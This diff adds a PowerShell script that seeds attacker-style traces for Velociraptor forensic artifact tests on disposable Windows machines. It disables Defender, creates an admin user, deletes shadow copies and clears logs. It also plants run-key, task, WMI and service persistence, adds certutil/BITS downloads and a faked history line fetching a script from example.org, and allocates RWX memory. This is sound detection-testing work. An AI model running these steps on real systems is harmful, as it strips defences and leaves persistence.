@@ -1,0 +1,229 @@
+<#
+Seed harmless traces for the Velociraptor artifact tests on Windows (marker: vrtest).
+
+ONLY for throw-away machines (GitHub Windows runner, disposable VM). It creates a local
+admin user, enables RDP, disables Defender real-time protection, registers services,
+a (never started) kernel driver service, WMI subscriptions, deletes shadow copies, ...
+Nothing here is malware: EICAR is the AV industry test string, the "injection" is a
+suspended thread in the script's own RWX memory, the driver is a dummy file.
+
+Usage (elevated):  $env:VRTEST_THROWAWAY = "1"; .\seed_windows.ps1 [-Velociraptor C:\path\velociraptor.exe]
+Writes C:\vrtest\seed_manifest.json: {"values": {...}, "steps": [...]} for artifact_test.py --seed-manifest
+#>
+param([string]$Velociraptor = "")
+$ErrorActionPreference = "Continue"
+if ($env:VRTEST_THROWAWAY -ne "1" -or -not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+    Write-Error "refusing: run elevated with VRTEST_THROWAWAY=1 on a throw-away machine only"; exit 1
+}
+$Root = "C:\vrtest"
+New-Item -ItemType Directory -Force -Path $Root, "$Root\app" | Out-Null
+$Manifest = @{ values = @{}; steps = @() }
+$Password = "Vrtest-Passw0rd!" + (Get-Random -Maximum 99999)
+function Step([string]$Name, [scriptblock]$Block) {
+    Write-Host "== $Name"
+    $ok = $true
+    try { & $Block } catch { $ok = $false; Write-Host "   (failed: $($_.Exception.Message))" }
+    $script:Manifest.steps += @{ name = $Name; ok = $ok }
+}
+function Save-Manifest { $Manifest | ConvertTo-Json -Depth 5 | Set-Content -Encoding UTF8 "$Root\seed_manifest.json" }
+
+Step "auditing, command line + script block logging, prefetch on server" {
+    foreach ($sub in "Logon", "Logoff", "Special Logon", "User Account Management", "Security Group Management",
+                     "Process Creation", "Other Object Access Events", "Security System Extension",
+                     "Audit Policy Change", "Credential Validation") {
+        auditpol /set /subcategory:"$sub" /success:enable /failure:enable | Out-Null
+    }
+    $k = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\Audit"
+    New-Item -Force $k | Out-Null; Set-ItemProperty $k ProcessCreationIncludeCmdLine_Enabled 1 -Type DWord
+    $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging"
+    New-Item -Force $k | Out-Null; Set-ItemProperty $k EnableScriptBlockLogging 1 -Type DWord
+    Set-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management\PrefetchParameters" EnablePrefetcher 3 -Type DWord
+    Set-Service SysMain -StartupType Automatic; Start-Service SysMain
+}
+
+Step "sysmon (Sysinternals, default config) for richer event logs" {
+    Invoke-WebRequest -UseBasicParsing https://download.sysinternals.com/files/Sysmon.zip -OutFile "$env:TEMP\Sysmon.zip"
+    Expand-Archive -Force "$env:TEMP\Sysmon.zip" "$env:TEMP\Sysmon"
+    & "$env:TEMP\Sysmon\Sysmon64.exe" -accepteula -i | Out-Null
+}
+
+Step "users: vrtest (local admin, RDP)" {
+    # New-LocalUser instead of "net user": net user asks Y/N for passwords > 14 chars and would hang
+    New-LocalUser -Name vrtest -Password (ConvertTo-SecureString $Password -AsPlainText -Force) -Description "vrtest seed user" -PasswordNeverExpires | Out-Null
+    Add-LocalGroupMember -Group Administrators -Member vrtest
+    Add-LocalGroupMember -Group "Remote Desktop Users" -Member vrtest
+}
+
+Step "network logons: failed then successful (4625/4624 type 3)" {
+    1..3 | ForEach-Object { net use \\127.0.0.1\C$ /user:vrtest wrong-password 2>$null | Out-Null }
+    net use \\127.0.0.1\C$ /user:vrtest $Password | Out-Null
+    net use \\127.0.0.1\C$ /delete /y | Out-Null
+}
+
+Step "powershell: script block with suspicious text, encoded command, PSReadline history" {
+    powershell -NoProfile -Command "Write-Output 'Invoke-Mimikatz -DumpCreds vrtest (text only)'" | Out-Null
+    $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes("Write-Output 'vrtest-encoded-command'"))
+    powershell -NoProfile -EncodedCommand $enc | Out-Null
+    $h = "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine"
+    New-Item -ItemType Directory -Force $h | Out-Null
+    Add-Content "$h\ConsoleHost_history.txt" "iwr http://example.org/vrtest.ps1 -OutFile vrtest.ps1 # vrtest-history"
+    Add-Content "$h\ConsoleHost_history.txt" "Get-ChildItem C:\vrtest # vrtest-history"
+}
+
+Step "executables: renamed certutil (svchost.exe), marker exe, hijack dll, run them" {
+    Copy-Item C:\Windows\System32\certutil.exe "$Root\svchost.exe"
+    Copy-Item C:\Windows\System32\whoami.exe "$Root\vrtest.exe"
+    Copy-Item C:\Windows\System32\version.dll "$Root\app\version.dll"
+    Copy-Item C:\Windows\System32\whoami.exe "$Root\app\vrtest_app.exe"
+    & "$Root\svchost.exe" -? 2>&1 | Out-Null
+    & "$Root\vrtest.exe" | Out-Null
+    & "$Root\app\vrtest_app.exe" | Out-Null
+}
+
+Step "persistence: run keys, scheduled task, service, kernel driver service (never started), startup lnk" {
+    Set-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" VRTest "$Root\vrtest.exe"
+    Set-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run" VRTestMachine "$Root\vrtest.exe /vrtest"
+    $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes("Write-Output vrtest-task"))
+    schtasks /create /tn "VRTestTask" /tr "powershell.exe -NoProfile -EncodedCommand $enc" /sc daily /st 03:17 /ru SYSTEM /f | Out-Null
+    schtasks /run /tn "VRTestTask" | Out-Null
+    sc.exe create VRTestSvc binPath= "C:\Windows\System32\cmd.exe /c echo vrtest" start= demand DisplayName= "vrtest seed service" | Out-Null
+    [IO.File]::WriteAllBytes("$Root\vrtest.sys", [byte[]](0x4D, 0x5A) + (New-Object byte[] 1022))
+    sc.exe create VRTestDrv type= kernel start= demand binPath= "$Root\vrtest.sys" DisplayName= "vrtest dummy driver" | Out-Null
+    $s = (New-Object -ComObject WScript.Shell).CreateShortcut("$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\vrtest.lnk")
+    $s.TargetPath = "$Root\vrtest.exe"; $s.Arguments = "/vrtest-startup"; $s.Save()
+}
+
+Step "WMI permanent event subscription (consumer runs cmd /c echo vrtest)" {
+    $filter = Set-WmiInstance -Namespace root\subscription -Class __EventFilter -Arguments @{
+        Name = "VRTestFilter"; EventNamespace = "root\cimv2"; QueryLanguage = "WQL"
+        Query = "SELECT * FROM __InstanceModificationEvent WITHIN 3600 WHERE TargetInstance ISA 'Win32_LocalTime' AND TargetInstance.Hour = 3" }
+    $consumer = Set-WmiInstance -Namespace root\subscription -Class CommandLineEventConsumer -Arguments @{
+        Name = "VRTestConsumer"; CommandLineTemplate = "cmd.exe /c echo vrtest" }
+    Set-WmiInstance -Namespace root\subscription -Class __FilterToConsumerBinding -Arguments @{ Filter = $filter; Consumer = $consumer } | Out-Null
+}
+
+Step "lateral movement patterns against localhost (service, WMI process, remote task)" {
+    sc.exe \\localhost create VRTestRemoteSvc binPath= "C:\Windows\System32\cmd.exe /c echo vrtest-remote" | Out-Null
+    Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{ CommandLine = "cmd.exe /c echo vrtest-wmi" } | Out-Null
+    schtasks /create /s localhost /tn "VRTestRemoteTask" /tr "cmd.exe /c echo vrtest" /sc once /st 23:59 /f | Out-Null
+}
+
+Step "files: zone identifier (7-zip.org download), ADS, timestomp, recent lnk, recycle bin" {
+    Copy-Item C:\Windows\System32\whoami.exe "$Root\vrtest_download.exe"
+    Set-Content "$Root\vrtest_download.exe" -Stream Zone.Identifier -Value "[ZoneTransfer]`r`nZoneId=3`r`nReferrerUrl=https://7-zip.org/`r`nHostUrl=https://7-zip.org/a/vrtest_download.exe"
+    Set-Content "$Root\vrtest_ads.txt" "vrtest visible content"
+    Set-Content "$Root\vrtest_ads.txt" -Stream "vrtest_hidden.exe" -Value ("MZ vrtest hidden stream " * 20)
+    Copy-Item C:\Windows\System32\whoami.exe "$Root\vrtest_stomped.exe"
+    $f = Get-Item "$Root\vrtest_stomped.exe"; $f.CreationTime = "2015-01-01 10:00"; $f.LastWriteTime = "2015-01-01 10:00"
+    Set-Content "$Root\vrtest_doc.txt" "vrtest document"
+    $s = (New-Object -ComObject WScript.Shell).CreateShortcut("$env:APPDATA\Microsoft\Windows\Recent\vrtest_doc.lnk")
+    $s.TargetPath = "$Root\vrtest_doc.txt"; $s.Save()
+    Set-Content "$Root\vrtest_deleted.txt" "vrtest deleted file"
+    Add-Type -AssemblyName Microsoft.VisualBasic
+    [Microsoft.VisualBasic.FileIO.FileSystem]::DeleteFile("$Root\vrtest_deleted.txt", "OnlyErrorDialogs", "SendToRecycleBin")
+}
+
+Step "downloads: BITS job, certutil url cache, browser history (Edge/Chrome headless)" {
+    bitsadmin /transfer vrtestjob /download /priority normal "https://example.org/?vrtest-bits" "$Root\vrtest_bits.html" | Out-Null
+    certutil -urlcache -split -f "https://example.org/?vrtest-certutil" "$Root\vrtest_certutil.html" | Out-Null
+    foreach ($b in @(
+        @{ exe = "${env:ProgramFiles(x86)}\Microsoft\Edge\Application\msedge.exe"; data = "$env:LOCALAPPDATA\Microsoft\Edge\User Data" },
+        @{ exe = "$env:ProgramFiles\Google\Chrome\Application\chrome.exe"; data = "$env:LOCALAPPDATA\Google\Chrome\User Data" })) {
+        if (Test-Path $b.exe) {
+            $p = Start-Process -PassThru $b.exe -ArgumentList "--headless=new", "--no-first-run", "--user-data-dir=`"$($b.data)`"", "--profile-directory=Default", "https://example.org/?vrtest-browser"
+            Start-Sleep 20; Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+            Get-Process | Where-Object { $_.Path -eq $b.exe } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+    }
+}
+
+Step "defender: EICAR detection (1116), exclusion (5007), then real-time off and EICAR kept for scans" {
+    $eicar = 'X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*'
+    Set-Content "$Root\eicar_detected.com" $eicar -NoNewline -ErrorAction SilentlyContinue
+    Start-Sleep 10
+    Add-MpPreference -ExclusionPath "$Root\excluded_vrtest" -ErrorAction SilentlyContinue
+    Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue
+    Set-Content "$Root\eicar.com" $eicar -NoNewline
+}
+
+Step "event log clearing (own log -> 104), shadow copy create + delete" {
+    New-EventLog -LogName VRTestLog -Source vrtest -ErrorAction SilentlyContinue
+    Write-EventLog -LogName VRTestLog -Source vrtest -EventId 1 -Message "vrtest event"
+    Clear-EventLog -LogName VRTestLog
+    (Get-WmiObject -List Win32_ShadowCopy).Create("C:\", "ClientAccessible") | Out-Null
+    vssadmin delete shadows /for=C: /quiet | Out-Null
+}
+
+Step "clipboard, synthetic UserAssist entry, explorer opens a document (jump list / recent docs)" {
+    Set-Clipboard -Value "vrtest clipboard marker"
+    # UserAssist value name is ROT13 of the path; data: count at offset 4, FILETIME at offset 60
+    $rot = -join ("$Root\vrtest.exe".ToCharArray() | ForEach-Object {
+        $c = [int]$_
+        if ($c -ge 65 -and $c -le 90) { [char](65 + ($c - 65 + 13) % 26) } elseif ($c -ge 97 -and $c -le 122) { [char](97 + ($c - 97 + 13) % 26) } else { $_ } })
+    $data = New-Object byte[] 72
+    [BitConverter]::GetBytes([uint32]3).CopyTo($data, 4)
+    [BitConverter]::GetBytes((Get-Date).ToFileTimeUtc()).CopyTo($data, 60)
+    $k = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\UserAssist\{CEBFF5CD-ACE2-4F4F-9178-9926F41749EA}\Count"
+    New-Item -Force $k -ErrorAction SilentlyContinue | Out-Null
+    New-ItemProperty -Force $k -Name $rot -PropertyType Binary -Value $data | Out-Null
+    Start-Process explorer.exe "$Root\vrtest_doc.txt"; Start-Sleep 5
+    Get-Process notepad -ErrorAction SilentlyContinue | Stop-Process -Force
+}
+
+Step "RDP to itself (127.0.0.2, user vrtest) - best effort, needs the runner desktop session" {
+    Set-ItemProperty "HKLM:\System\CurrentControlSet\Control\Terminal Server" fDenyTSConnections 0
+    Set-ItemProperty "HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp" UserAuthentication 0
+    Enable-NetFirewallRule -DisplayGroup "Remote Desktop" -ErrorAction SilentlyContinue
+    cmdkey /generic:TERMSRV/127.0.0.2 /user:vrtest /pass:$Password | Out-Null
+    $p = Start-Process -PassThru mstsc.exe "/v:127.0.0.2 /w:800 /h:600"
+    Start-Sleep 60
+    Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+    (quser 2>$null) -match "vrtest" | ForEach-Object { if ($_ -match "\s(\d+)\s") { logoff $Matches[1] } }
+}
+
+Step "marker process: YARA marker in memory, RWX region with suspended thread, mutex, named pipes" {
+    $code = @'
+using System; using System.Runtime.InteropServices; using System.Threading; using System.IO.Pipes;
+public static class VrTest {
+    [DllImport("kernel32")] static extern IntPtr VirtualAlloc(IntPtr a, UIntPtr s, uint t, uint p);
+    [DllImport("kernel32")] static extern IntPtr CreateThread(IntPtr a, UIntPtr s, IntPtr start, IntPtr p, uint f, out uint id);
+    public static string Marker;
+    public static void Run() {
+        Marker = string.Concat(System.Linq.Enumerable.Repeat("VRTEST_YARA_MARKER_7f3a", 8));
+        IntPtr mem = VirtualAlloc(IntPtr.Zero, (UIntPtr)4096, 0x3000, 0x40);      // MEM_COMMIT|RESERVE, PAGE_EXECUTE_READWRITE
+        byte[] code = new byte[] { 0x56, 0x52, 0x54, 0x45, 0x53, 0x54, 0xC3 };    // "VRTEST" + ret, never executed
+        Marshal.Copy(code, 0, mem, code.Length);
+        uint id; CreateThread(IntPtr.Zero, UIntPtr.Zero, mem, IntPtr.Zero, 0x4, out id); // CREATE_SUSPENDED
+        Mutex m = new Mutex(false, "Global\\vrtest_mutex");
+        foreach (string name in new[] { "csexecsvc_vrtest", "msagent_vrtest" }) {
+            string n = name;
+            new Thread(() => { while (true) { using (var s = new NamedPipeServerStream(n, PipeDirection.InOut, 1)) { s.WaitForConnection(); } } }) { IsBackground = true }.Start();
+        }
+        Thread.Sleep(Timeout.Infinite);
+    }
+}
+'@
+    Set-Content "$Root\vrtest-proc.cs.txt" $code
+    $ps = "Add-Type -TypeDefinition (Get-Content -Raw '$Root\vrtest-proc.cs.txt') -ReferencedAssemblies System.Core; [VrTest]::Run() # vrtest-proc"
+    $p = Start-Process -PassThru -WindowStyle Hidden powershell.exe -ArgumentList "-NoProfile", "-Command", $ps
+    $Manifest.values.marker_pid = $p.Id
+    Start-Sleep 10
+}
+
+Step "amcache / PCA refresh (compatibility appraiser), SRUM flush (restart DPS)" {
+    schtasks /run /tn "\Microsoft\Windows\Application Experience\Microsoft Compatibility Appraiser" | Out-Null
+    Start-Sleep 90
+    Stop-Service DPS -Force -ErrorAction SilentlyContinue; Start-Service DPS -ErrorAction SilentlyContinue
+}
+
+Step "manifest values for the collection (driver SHA1 from Amcache for the LolDrivers IOC test)" {
+    $Manifest.values.vrtest_exe_sha1 = (Get-FileHash -Algorithm SHA1 "$Root\vrtest.exe").Hash.ToLower()
+    if ($Velociraptor -and (Test-Path $Velociraptor)) {
+        $q = "SELECT * FROM Artifact.Windows.Forensics.Amcache(InventoryDriverBinary='Y', source='InventoryDriverBinary') WHERE SHA1 AND DriverName LIMIT 1"
+        $row = & $Velociraptor query --format jsonl $q 2>$null | Select-Object -First 1 | ConvertFrom-Json
+        if ($row) { $Manifest.values.driver_sha1 = "$($row.SHA1)".ToLower(); $Manifest.values.driver_name = Split-Path -Leaf "$($row.DriverName)" }
+    }
+}
+
+Save-Manifest
+Write-Host "seed done: $((@($Manifest.steps | Where-Object { $_.ok })).Count)/$($Manifest.steps.Count) steps ok, manifest $Root\seed_manifest.json"
